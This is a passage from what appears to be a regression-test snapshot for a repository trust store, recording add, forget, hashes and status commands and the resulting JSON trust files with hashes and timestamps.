\\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T10:00:00.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of clone>.json private \"{\\n  \\\"root\\\": \\\"<dir>/clone\\\",\\n  \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of clone/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/clone/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-03T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\"","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T10:00:00.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
+add main/.git 0 2026-01-01T00:00:10Z
+ok nothing
+add main/.git 1 2026-01-01T00:00:11Z
+ok nothing
+add main/.git 2 2026-01-01T00:00:12Z
+ok nothing
+add main/.git 3 2026-01-01T00:00:13Z
+ok nothing
+add main/.git 4 2026-01-01T00:00:14Z
+ok nothing
+add main/.git 5 2026-01-01T00:00:15Z
+ok nothing
+add main/.git 6 2026-01-01T00:00:16Z
+ok nothing
+add main/.git 7 2026-01-01T00:00:17Z
+ok nothing
+add main/.git 8 2026-01-01T00:00:18Z
+ok nothing
+add main/.git 9 2026-01-01T00:00:19Z
+ok nothing
+add main/.git 10 2026-01-01T00:00:20Z
+ok nothing
+add main/.git 11 2026-01-01T00:00:21Z
+ok nothing
+add main/.git 12 2026-01-01T00:00:22Z
+ok nothing
+add main/.git 13 2026-01-01T00:00:23Z
+ok nothing
+add main/.git 14 2026-01-01T00:00:24Z
+ok nothing
+add main/.git 15 2026-01-01T00:00:25Z
+ok nothing
+add main/.git 16 2026-01-01T00:00:26Z
+ok nothing
+add main/.git 17 2026-01-01T00:00:27Z
+ok nothing
+add main/.git 18 2026-01-01T00:00:28Z
+ok nothing
+add main/.git 19 2026-01-01T00:00:29Z
+ok nothing
+add main/.git 20 2026-01-01T00:00:30Z
+ok nothing
+add main/.git 21 2026-01-01T00:00:31Z
+ok nothing
+add main/.git 22 2026-01-01T00:00:32Z
+ok nothing
+add main/.git 23 2026-01-01T00:00:33Z
+ok nothing
+add main/.git 24 2026-01-01T00:00:34Z
+ok nothing
+add main/.git 25 2026-01-01T00:00:35Z
+ok nothing
+add main/.git 26 2026-01-01T00:00:36Z
+ok nothing
+add main/.git 27 2026-01-01T00:00:37Z
+ok nothing
+add main/.git 28 2026-01-01T00:00:38Z
+ok nothing
+add main/.git 29 2026-01-01T00:00:39Z
+ok nothing
+add main/.git 30 2026-01-01T00:00:40Z
+ok nothing
+add main/.git 31 2026-01-01T00:00:41Z
+ok nothing
+add main/.git 32 2026-01-01T00:00:42Z
+ok nothing
+add main/.git 33 2026-01-01T00:00:43Z
+ok nothing
+add main/.git 34 2026-01-01T00:00:44Z
+ok nothing
+hashes main/.git
+ok [{"root":"<dir>/main/.git","sha256":"3","trustedAt":"2026-01-01T00:00:13Z"},{"root":"<dir>/main/.git","sha256":"4","trustedAt":"2026-01-01T00:00:14Z"},{"root":"<dir>/main/.git","sha256":"5","trustedAt":"2026-01-01T00:00:15Z"},{"root":"<dir>/main/.git","sha256":"6","trustedAt":"2026-01-01T00:00:16Z"},{"root":"<dir>/main/.git","sha256":"7","trustedAt":"2026-01-01T00:00:17Z"},{"root":"<dir>/main/.git","sha256":"8","trustedAt":"2026-01-01T00:00:18Z"},{"root":"<dir>/main/.git","sha256":"9","trustedAt":"2026-01-01T00:00:19Z"},{"root":"<dir>/main/.git","sha256":"10","trustedAt":"2026-01-01T00:00:20Z"},{"root":"<dir>/main/.git","sha256":"11","trustedAt":"2026-01-01T00:00:21Z"},{"root":"<dir>/main/.git","sha256":"12","trustedAt":"2026-01-01T00:00:22Z"},{"root":"<dir>/main/.git","sha256":"13","trustedAt":"2026-01-01T00:00:23Z"},{"root":"<dir>/main/.git","sha256":"14","trustedAt":"2026-01-01T00:00:24Z"},{"root":"<dir>/main/.git","sha256":"15","trustedAt":"2026-01-01T00:00:25Z"},{"root":"<dir>/main/.git","sha256":"16","trustedAt":"2026-01-01T00:00:26Z"},{"root":"<dir>/main/.git","sha256":"17","trustedAt":"2026-01-01T00:00:27Z"},{"root":"<dir>/main/.git","sha256":"18","trustedAt":"2026-01-01T00:00:28Z"},{"root":"<dir>/main/.git","sha256":"19","trustedAt":"2026-01-01T00:00:29Z"},{"root":"<dir>/main/.git","sha256":"20","trustedAt":"2026-01-01T00:00:30Z"},{"root":"<dir>/main/.git","sha256":"21","trustedAt":"2026-01-01T00:00:31Z"},{"root":"<dir>/main/.git","sha256":"22","trustedAt":"2026-01-01T00:00:32Z"},{"root":"<dir>/main/.git","sha256":"23","trustedAt":"2026-01-01T00:00:33Z"},{"root":"<dir>/main/.git","sha256":"24","trustedAt":"2026-01-01T00:00:34Z"},{"root":"<dir>/main/.git","sha256":"25","trustedAt":"2026-01-01T00:00:35Z"},{"root":"<dir>/main/.git","sha256":"26","trustedAt":"2026-01-01T00:00:36Z"},{"root":"<dir>/main/.git","sha256":"27","trustedAt":"2026-01-01T00:00:37Z"},{"root":"<dir>/main/.git","sha256":"28","trustedAt":"2026-01-01T00:00:38Z"},{"root":"<dir>/main/.git","sha256":"29","trustedAt":"2026-01-01T00:00:39Z"},{"root":"<dir>/main/.git","sha256":"30","trustedAt":"2026-01-01T00:00:40Z"},{"root":"<dir>/main/.git","sha256":"31","trustedAt":"2026-01-01T00:00:41Z"},{"root":"<dir>/main/.git","sha256":"32","trustedAt":"2026-01-01T00:00:42Z"},{"root":"<dir>/main/.git","sha256":"33","trustedAt":"2026-01-01T00:00:43Z"},{"root":"<dir>/main/.git","sha256":"34","trustedAt":"2026-01-01T00:00:44Z"}]
+forget main/.git 3
+ok true
+forget main/.git 2
+ok false
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":null,"source":"regression.setup[0]"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"26a445a736ae1d4d3a21b511c2ff6b19f02712207e1ee561e34106c573624432","state":"changed","trustedAt":"2026-01-01T00:00:44Z","trustedSha256":"34"}
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/<name of clone>.json private \"{\\n  \\\"root\\\": \\\"<dir>/clone\\\",\\n  \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n  \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n}\\n\"","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of clone/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/clone/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"2\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"655cdfc23a2d398a58dd6e4530de52b2c8db2dcc64f5857845ff4385b8fccb98\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone/.git\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-03T10:00:00.000Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/clone\\\",\\n      \\\"sha256\\\": \\\"c187fc8a9700ac34da6a8c889444115529a8bb6fb5375c793cf979b236d386fa\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:08.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\"","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"4\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:14Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"5\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:15Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"6\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:16Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"7\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:17Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"8\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:18Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"9\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:19Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"10\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:20Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"11\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:21Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"12\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:22Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"13\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:23Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"14\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:24Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"15\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:25Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"16\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:26Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"17\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:27Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"18\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:28Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"19\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:29Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"20\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:30Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"21\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:31Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"22\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:32Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"23\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:33Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"24\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:34Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"25\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:35Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"26\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:36Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"27\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:37Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"28\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:38Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"29\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:39Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"30\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:40Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"31\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:41Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"32\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:42Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"33\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:43Z\\\"\\n    },\\n    {\\n      \\\"root\\\": \\\"<dir>/main/.git\\\",\\n      \\\"sha256\\\": \\\"34\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-01T00:00:44Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
